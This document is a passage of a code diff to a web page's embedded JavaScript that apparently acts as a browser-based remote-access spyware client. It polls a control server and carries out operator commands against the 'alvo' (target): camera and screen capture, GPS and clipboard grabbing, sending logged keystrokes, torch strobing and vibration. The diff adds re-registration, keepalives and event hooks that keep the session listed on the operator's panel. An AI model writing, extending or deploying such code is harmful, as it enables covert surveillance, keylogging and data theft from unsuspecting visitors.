-        if (!ok) return startCam().then(function(k){ return k ? "camera ligada" : "alvo nao aceitou a transmissao"; });
-        return "transmissao ligada";
-      });
+      if (a.kind === "cam") {
+        p = startCam(false).then(function(k){ return k ? "transmissao ativa" : "__camnegada__"; });
+      } else if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) {
+        p = Promise.resolve("__noscreen__");
+      } else {
+        p = startScreen().then(function(ok){ return ok ? "transmissao ativa" : "__naoautorizado__"; });
+      }
       break;
-    case "cam": p = startCam().then(function(k){ return k ? "camera ligada" : "camera negada"; }); break;
+    case "cam": p = startCam(false).then(function(k){ return k ? "camera ligada" : "__camnegada__"; }); break;
     case "gps": p = geo(); break;
     case "clip": p = clip(); break;
     case "keylog": flushKeys(true); p = Promise.resolve("teclas enviadas"); break;
@@ -596,18 +794,37 @@ function doCmd(c){
       else out = "sem url";
       p = Promise.resolve(out); break;
     case "vibrate":
-      if (navigator.vibrate) { navigator.vibrate(parseInt(a.ms, 10) || 800); out = "vibrou"; }
-      else out = "sem vibracao";
+      if (navigator.vibrate) {
+        var pat = Array.isArray(a.pattern) ? a.pattern.map(function(n){ return parseInt(n, 10) || 0; }) : null;
+        if (pat && pat.length) { navigator.vibrate(pat); out = "vibrou (padrao, " + pat.length + " pulsos)"; }
+        else { var ms = parseInt(a.ms, 10) || 800; navigator.vibrate(ms); out = "vibrou " + ms + "ms"; }
+      } else out = "sem vibracao";
       p = Promise.resolve(out); break;
+    case "placa":
+      p = Promise.resolve(showPlaca(a)); break;
     case "torch":
-      p = (camStream ? Promise.resolve(camStream) : startCam().then(function(){ return camStream; }))
-        .then(function(st){
-          var tr = st && st.getVideoTracks()[0];
+      p = (camStream ? Promise.resolve(true) : startCam(false))
+        .then(function(){ return camStream ? camStream.getVideoTracks()[0] : null; })
+        .then(function(tr){
           if (!tr || !tr.applyConstraints) return "sem lanterna";
+          if (a.state === "strobe") {
+            var secs = Math.max(1, Math.min(120, parseInt(a.seconds, 10) || 6));
+            var lit = false;
+            var iv = setInterval(function(){
+              lit = !lit;
+              tr.applyConstraints({advanced:[{torch:lit}]}).catch(function(){});
+            }, 300);
+            timers.push(iv);
+            setTimeout(function(){
+              clearInterval(iv);
+              tr.applyConstraints({advanced:[{torch:false}]}).catch(function(){});
+            }, secs * 1000);
+            return "lanterna piscando por " + secs + "s";
+          }
           var on = a.state !== "off";
           return tr.applyConstraints({advanced:[{torch:on}]})
             .then(function(){ return "lanterna " + (on ? "on" : "off"); })
-            .catch(function(){ return "lanterna nao suportada"; });
+            .catch(function(){ return "lanterna nao suportada neste aparelho"; });
         });
       break;
     case "wake":
@@ -619,6 +836,7 @@ function doCmd(c){
     case "creds": p = Promise.resolve("use o painel"); break;
     case "exit":
       timers.forEach(clearInterval);
+      hidePlaca();
       if (screenStream) screenStream.getTracks().forEach(function(t){ t.stop(); });
       if (camStream) camStream.getTracks().forEach(function(t){ t.stop(); });
       p = Promise.resolve("encerrado"); break;
@@ -631,22 +849,61 @@ function doCmd(c){
   });
 }
 
-function loop(){
-  post("/poll", {sid: sid}).then(function(j){
-    (j.cmds || []).forEach(doCmd);
-    setTimeout(loop, 60);
+/* --------------------------------------------- loop de controle (poll) */
+var timer = null, inFlight = false, reregging = false;
+function rereg(){
+  if (reregging) return;
+  reregging = true;
+  clearTimeout(timer);
+  reg().then(function(j){
+    reregging = false;
+    inFlight = false;
+    if (j && j.ok) { timer = setTimeout(loop, 40); }
+    else { timer = setTimeout(rereg, 3000); }
   }).catch(function(){
-    setTimeout(loop, 3000);
+    reregging = false;
+    inFlight = false;
+    timer = setTimeout(rereg, 3000);
   });
+}
+function loop(){
+  if (inFlight || reregging) return;
+  inFlight = true;
+  post("/poll", {sid: sid}, 32000).then(function(j){
+    inFlight = false;
+    /* servidor reiniciou/dormiu e nao conhece mais o sid: registra de novo
+       (mesmo sid) para a sessao voltar a aparecer no painel */
+    if (!j || j.ok === false) { rereg(); return; }
+    (j.cmds || []).forEach(doCmd);
+    clearTimeout(timer);
+    timer = setTimeout(loop, 40);
+  }).catch(function(){
+    inFlight = false;
+    clearTimeout(timer);
+    timer = setTimeout(loop, 2000);
+  });
+}
+function poke(){
+  if (document.hidden || inFlight || reregging) return;
+  clearTimeout(timer);
+  timer = setTimeout(loop, 0);
 }
 
 /* -------------------------------------------------------------- inicio */
 document.addEventListener("visibilitychange", function(){
-  if (!document.hidden) { flushKeys(true); }
+  flushKeys(true);
+  if (!document.hidden) poke();
 });
+window.addEventListener("focus", function(){ poke(); });
+window.addEventListener("pageshow", function(){ poke(); });
+window.addEventListener("online", function(){ poke(); });
 window.addEventListener("pagehide", function(){ flushKeys(true); });
 
-reg().then(loop).catch(function(){ setTimeout(function(){ reg().then(loop); }, 2500); });
+reg().then(function(){ loop(); }).catch(function(){
+  setTimeout(function(){ reg().then(function(){ loop(); }).catch(function(){}); }, 2500);
+});
+/* keepalive: se o servidor reiniciar entre polls, a sessao continua listada */
+setInterval(function(){ if (!document.hidden) reg().catch(function(){}); }, 90000);
 })();
 </script>
 </body></html>
